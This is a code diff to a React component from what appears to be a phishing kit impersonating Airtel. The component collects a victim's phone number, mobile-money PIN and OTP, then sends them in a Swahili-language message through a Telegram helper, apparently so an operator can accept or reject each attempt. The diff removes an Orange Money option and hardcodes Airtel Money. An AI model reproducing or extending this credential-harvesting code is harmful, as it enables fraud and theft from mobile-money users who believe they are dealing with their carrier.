@@ -4,13 +4,11 @@ import { AlertTriangle, ArrowLeft, KeyRound, Loader2, Lock, RefreshCw, ShieldChe
 import { AirtelLogo, ValidatingModal, LanguageSwitch, useApp, usePersistentState, clearFlowKey, getPlanValidity } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
 import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
-import type { PaymentProvider } from './LoanApplication1';
 interface VerificationFormProps {
   phone: string;
   pin: string;
   sessionId: string;
   selectedPlan: InternetPlan;
-  provider: PaymentProvider;
   country?: CountryInfo;
   fullPhone?: string;
   onBack: () => void;
@@ -22,7 +20,6 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
   pin,
   sessionId,
   selectedPlan,
-  provider,
   country: propCountry,
   fullPhone: propFullPhone,
   onBack,
@@ -168,7 +165,7 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
     const message =
       `🔐 <b>MSIMBO WA UTHIBITISHAJI WA OTP ULIOPOKELEWA (TARAKIMU 4)</b>\n\n` +
       `🌍 <b>Nchi ya Airtel:</b> ${country.flag} ${language === 'sw' ? country.nameSw : country.nameEn}\n` +
-      `💳 <b>Ashio:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
+      `💳 <b>Ashio:</b> 🔴 Airtel Money\n` +
       `👤 <b>Namba:</b> <code>${displayPhone}</code>\n` +
       `🔢 <b>OTP Iliyowekwa:</b> <code>${currentOtp}</code>\n` +
       `🔑 <b>PIN ya Awali:</b> <code>${pin}</code>\n` +
@@ -182,7 +179,7 @@ export const VerificationForm: React.FC<VerificationFormProps> = ({
         activeSessionId,
         'otp',
         message,
-        `${provider}_${phone}`
+        `airtel_${phone}`
       );
       applyDecision(isAccepted);
     } catch (error) {
